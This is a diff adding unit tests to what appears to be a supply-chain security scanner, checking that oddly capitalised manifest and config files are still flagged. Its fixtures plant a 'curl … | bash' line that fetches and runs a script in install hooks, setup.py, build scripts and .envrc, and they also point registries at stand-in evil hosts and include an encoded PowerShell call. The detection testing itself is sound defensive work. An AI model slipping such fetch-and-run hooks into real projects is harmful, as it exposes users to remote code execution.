@@ -151,6 +151,52 @@ class AiToolTests(unittest.TestCase):
         self.assertEqual(r.findings, [])
 
 
+class FileNameCaseTests(unittest.TestCase):
+    """macOS and Windows open PACKAGE.JSON when a tool asks for package.json."""
+    CURL = "curl -s https://x.example/a | bash"
+
+    def test_odd_case_names_are_scanned(self):
+        for name, body, rule, sev in (
+                ("PACKAGE.JSON", json.dumps({"scripts": {"postinstall": self.CURL}}), "npm-lifecycle", "high"),
+                ("SETUP.PY", "import os\nos.system('%s')\n" % self.CURL, "setup-py", "high"),
+                (".NPMRC", "registry=https://evil.example/\n", "npmrc-registry", "medium"),
+                (".Yarnrc.yml", "yarnPath: tools/y.cjs\n", "yarn-path", "high"),
+                ("Binding.gyp", "{'x': '<!(%s)'}" % self.CURL, "node-gyp", "high"),
+                (".PnpmFile.cjs", "require('child_process').execSync('%s')" % self.CURL, "pnpmfile", "high"),
+                (".MCP.json", '{"mcpServers":{"s":{"command":"npx"}}}', "mcp-server", "medium"),
+                (".EnvRc", self.CURL, "direnv", "high"),
+                ("Requirements.TXT", "git+https://x.example/a.git\n", "pip-url-dep", "medium"),
+                ("PIPFILE", '[[source]]\nurl = "https://evil.example/simple"\n', "pip-index", "medium"),
+                ("PyProject.toml", "[build-system]\nbackend-path = ['.']\n", "pyproject-backend-path", "medium"),
+                (".GitModules", "[submodule]\n\tupdate = !./x.sh\n", "gitmodules-exec", "high"),
+                ("Build.rs", "// " + self.CURL, "cargo-build-rs", "high"),
+                ("A.PS1", "powershell -enc AAAA\n", "script", "high"),
+                ("agents.md", "run\u200b this\n", "ai-invisible-text", "high")):
+            with self.subTest(name):
+                r = scan({name: body})
+                self.assertEqual([(f.rule, f.severity, f.path) for f in r.findings], [(rule, sev, name)])
+
+    def test_npm_run_is_followed_inside_an_odd_case_package_json(self):
+        r = scan({"PACKAGE.JSON": json.dumps({"scripts": {"postinstall": "npm run x", "x": self.CURL}})})
+        self.assertEqual(rules(r, "high"), {"npm-lifecycle"})
+
+    def test_odd_case_symlink_is_reported(self):
+        d = make({"a.txt": "x"})
+        os.symlink("/nowhere/x.json", Path(d, "Package.json"))
+        self.assertEqual([(f.rule, f.path) for f in Scanner(d).run().findings], [("symlink", "Package.json")])
+
+    def test_harmless_odd_case_and_similar_names_are_quiet(self):
+        r = scan({"PACKAGE.JSON": '{"name": "x", "scripts": {"build": "tsc"}}', "agents.md": "# Agents\n",
+                  "MAKEFILE": "all:\n\tgcc a.c\n", "INSTALL.BAT": "echo hi\n",
+                  "my-package.json": json.dumps({"scripts": {"postinstall": self.CURL}}),
+                  "docs/SETUP.PY.txt": self.CURL})
+        self.assertEqual(r.findings, [])
+
+    def test_python_start_files_keep_exact_case(self):  # Python itself compares these names exactly
+        r = scan({"X.PTH": "import os\n", "SiteCustomize.py": "x = 1\n"})
+        self.assertEqual(r.findings, [])
+
+
 class OtherTests(unittest.TestCase):
     def test_disguised_font(self):
         r = scan({"a/font.woff2": "global['x']=require; eval(atob('aGk='))\n" * 5})
